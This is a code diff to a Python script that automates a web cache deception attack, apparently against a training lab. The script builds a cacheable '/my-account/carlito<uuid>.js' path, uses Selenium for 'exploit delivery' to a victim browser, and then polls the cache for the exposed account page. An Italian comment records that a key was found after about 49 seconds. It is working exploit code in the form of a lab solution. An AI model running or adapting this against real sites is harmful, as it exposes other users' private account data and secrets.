@@ -244,6 +244,10 @@ response = get_with_cache_retry(
 
 time.sleep(2)
 
+if response.status_code != 200:
+    print_step("STOP", f"Initial request to {base_url}/ returned HTTP {response.status_code}. EXITING...")
+    sys.exit(1)
+
 print_step("BEFORE LOGIN", f"GET {base_url}/my-account")
 response = get_with_cache_retry(
     session,
@@ -362,20 +366,22 @@ time.sleep(2)
 
 cache_status = response.headers.get("X-Cache", "").strip()
 cache_max_age = get_max_age(response)
-for i in range(0, 30):
+for i in range(0, 120):
     if cache_status.casefold().startswith("hit") and cache_max_age is not None:
         # generate a new uuid for the next request to avoid hitting the cache again
         uuid = str(int(time.time() * 1000))
         caching_path = "/my-account" + "/carlito" + uuid + ".js"
         page_to_be_cached = base_url + caching_path
         print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
-        if(start_selenium(lab_id, page_to_be_cached) == 1):
+        if(start_selenium(lab_id, uuid, page_to_be_cached) == 1):
             print_step(
                 "SELENIUM AUTOMATION",
                 "Successfully completed the exploit delivery.",
             )
 
-            time_to_wait = cache_max_age - 10 + i
+            # time_to_wait = cache_max_age - 10 + i
+            time_to_wait = i
+            ## trovata una key dopo circa 49 secondi totali, da verificare
 
             print_step(
                 "WAITING FOR CACHE EXPOSURE",
